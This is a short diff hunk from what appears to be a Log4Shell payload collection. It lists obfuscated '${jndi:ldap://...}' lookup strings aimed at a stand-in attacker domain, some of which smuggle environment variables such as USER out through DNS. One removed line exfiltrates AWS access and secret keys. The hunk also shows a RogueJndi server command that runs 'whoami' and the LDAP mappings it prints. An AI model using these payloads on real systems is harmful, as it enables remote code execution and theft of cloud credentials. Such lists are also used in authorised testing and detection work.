@@ -24,7 +24,6 @@ ${jndi:${lower:l}${lower:d}a${lower:p}://loc${upper:a}lhost:1389/rce}
 ${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap${env:NaN:-:}//[ATTACKER.DOMAIN.TLD]/a}
 ${${env:BARFOO:-j}ndi${env:BARFOO:-:}${env:BARFOO:-l}dap${env:BARFOO:-:}//[ATTACKER.DOMAIN.TLD]/a}
 ${jndi:ldap://${env:USER}.${env:USERNAME}.[ATTACKER.DOMAIN.TLD]:1389/
-${jndi:ldap://${env:USER}.${env:USERNAME}.[ATTACKER.DOMAIN.TLD]:1389/${env:AWS_ACCESS_KEY_ID}/${env:AWS_SECRET_ACCESS_KEY}
     java -jar target/RogueJndi-1.1.jar --command "whoami" --hostname "10.10.10.10"
     Mapping ldap://10.10.10.11:1389/ to artsploit.controllers.RemoteReference
     Mapping ldap://10.10.10.11:1389/o=reference to artsploit.controllers.RemoteReference
